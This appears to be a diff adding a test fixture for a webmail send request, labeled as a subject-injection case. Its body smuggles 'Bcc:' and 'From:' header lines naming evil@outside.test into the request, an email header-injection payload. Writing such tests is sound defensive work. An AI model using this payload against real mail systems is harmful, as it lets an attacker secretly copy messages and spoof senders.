@@ -1,0 +1,10 @@
+_token=JM2H89osr6UnjvlaxHJX7zQJC0S9Z8TD
+_task=mail
+_action=send
+_id=5813785766b0b5941707b9
+_from=1
+_to=friend@outside.test
+_subject=E3-06 subj inject
+Bcc: evil@outside.test
+From: evil@outside.test
+_message=hello subject inject
